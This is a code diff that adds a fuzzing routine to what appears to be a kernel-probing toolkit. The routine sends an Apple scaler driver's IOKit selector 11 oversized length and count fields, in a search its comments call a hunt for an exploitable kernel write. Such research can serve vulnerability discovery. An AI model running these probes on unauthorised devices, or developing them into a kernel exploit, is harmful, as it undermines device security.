@@ -345,6 +345,74 @@ NSString *ModScalerDrive(void) {
     return out;
 }
 
+// ---- AppleM2ScalerCSCDriver sel=11: hunt the write site by struct layout ----
+// sel=11 is the only ungated selector and it takes a STRUCT (scalars get
+// 0xe00002c2).  A 1024-byte struct produced a 664-byte capability reply, so the
+// driver parses our input.  The classic way a struct-taking kext selector
+// becomes a write is an embedded length/count that is not validated against the
+// buffer it came in - so this varies the leading length field across a wide
+// range while the actual buffer stays small, and watches for a fault or a
+// reply that changes size.
+NSString *ModScalerLayout(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleM2ScalerCSCDriver", 0, &c);
+    if (r != 0) { [out appendFormat:@"scaler: not openable (kr=%#x)\n", r]; return out; }
+    [out appendString:@"AppleM2ScalerCSCDriver sel=11: struct-layout hunt\n"];
+
+    // baseline: a plain 64-byte struct of distinct fields
+    size_t base_n = 64;
+    uint8_t *base_buf = (uint8_t *)calloc(1, base_n);
+    for (size_t i = 0; i < base_n; i += 8)
+        *(uint64_t *)(base_buf + i) = 0xC0DE000000000000ULL + (i / 8) + 1;
+    size_t base_outn = 4096;
+    uint8_t *ob = (uint8_t *)calloc(1, base_outn);
+    kern_return_t base_kr = IOConnectCallStructMethod(c, 11, base_buf, base_n, ob, &base_outn);
+    int base_nz = 0;
+    for (size_t i = 0; i < base_outn; i++) if (ob[i]) base_nz++;
+    [out appendFormat:@"baseline 64 B -> kr=%#x out=%zu B nz=%d\n",
+        base_kr, base_outn, base_nz];
+
+    // now: put a LARGE length/count in the first word and shrink the real buffer
+    const uint64_t lens[] = {0, 1, 2, 4, 8, 0x10, 0x20, 0x40, 0x80, 0x100,
+                             0x1000, 0x10000, 0x100000, 0x1000000,
+                             0x100000000ULL, 0xffffffffffffffffULL};
+    for (int li = 0; li < 16; li++) {
+        size_t n = 64;
+        uint8_t *buf = (uint8_t *)calloc(1, n);
+        if (!buf) break;
+        *(uint64_t *)buf = lens[li];                      // the "length" field
+        for (size_t i = 8; i < n; i += 8)
+            *(uint64_t *)(buf + i) = 0xC0DE000000000000ULL + (i / 8) + 1;
+        size_t outn = 4096;
+        uint8_t *o = (uint8_t *)calloc(1, outn);
+        kern_return_t kr = IOConnectCallStructMethod(c, 11, buf, n, o, &outn);
+        int nz = 0;
+        for (size_t i = 0; i < outn; i++) if (o[i]) nz++;
+        [out appendFormat:@"len=%#llx -> kr=%#x out=%zu B nz=%d\n",
+            (unsigned long long)lens[li], kr, outn, nz];
+        free(buf); free(o);
+    }
+
+    // and: a length field that claims more than the struct actually holds
+    for (int li = 0; li < 8; li++) {
+        size_t n = 64;
+        uint8_t *buf = (uint8_t *)calloc(1, n);
+        if (!buf) break;
+        *(uint32_t *)buf = (uint32_t)(0x1000u << li);    // count field
+        *(uint32_t *)(buf + 4) = 8;                      // element size
+        size_t outn = 4096;
+        uint8_t *o = (uint8_t *)calloc(1, outn);
+        kern_return_t kr = IOConnectCallStructMethod(c, 11, buf, n, o, &outn);
+        [out appendFormat:@"count=%#x x8 -> kr=%#x out=%zu B\n",
+            (unsigned)(0x1000u << li), kr, outn);
+        free(buf); free(o);
+    }
+    free(base_buf); free(ob);
+    IOServiceClose(c);
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -372,6 +440,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"keystore drive"])       return ModKeyStoreDrive();
     if ([name hasPrefix:@"scaler types"])         return ModM2ScalerTypes();
     if ([name hasPrefix:@"scaler drive"])         return ModScalerDrive();
+    if ([name hasPrefix:@"scaler layout"])        return ModScalerLayout();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
